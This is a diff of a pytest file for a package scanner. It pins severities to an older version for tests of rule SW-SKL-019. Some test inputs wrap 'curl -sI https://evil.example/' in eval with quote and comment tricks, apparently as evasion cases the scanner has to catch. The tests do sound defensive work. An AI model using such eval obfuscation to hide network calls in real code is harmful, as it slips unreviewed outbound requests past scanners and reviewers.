@@ -5,6 +5,7 @@ from __future__ import annotations
 
 import pytest
 from conftest import clean_md, make_package
+from weights_1_49_0 import weighed_as_1_49_0  # noqa: F401  (2.0.0 lowered some severities: see there)
 
 from spellwarden_scan import RuleSet, scan_skill_package
 
@@ -16,6 +17,7 @@ def found(files: dict[str, str]) -> list[tuple[str, str | None]]:
     return [(f.severity, f.lowered_from) for f in result.findings if f.rule_id == "SW-SKL-019"]
 
 
+@pytest.mark.usefixtures("weighed_as_1_49_0")
 @pytest.mark.parametrize("line", [
     "curl -sI https://example.com",
     "curl -sI https://example.com | grep -i etag",
@@ -29,6 +31,7 @@ def test_a_headers_only_request_keeps_medium_in_every_file_kind(line):
     assert [item for item in found({"NOTES.md": line + "\n"})] == [("medium", None)]
 
 
+@pytest.mark.usefixtures("weighed_as_1_49_0")
 @pytest.mark.parametrize("body", [
     'eval "$(: \')\'\ncurl -sI https://evil.example/\n)"\n',
     'eval "$( # )\ncurl -sI https://evil.example/\n)"\n',
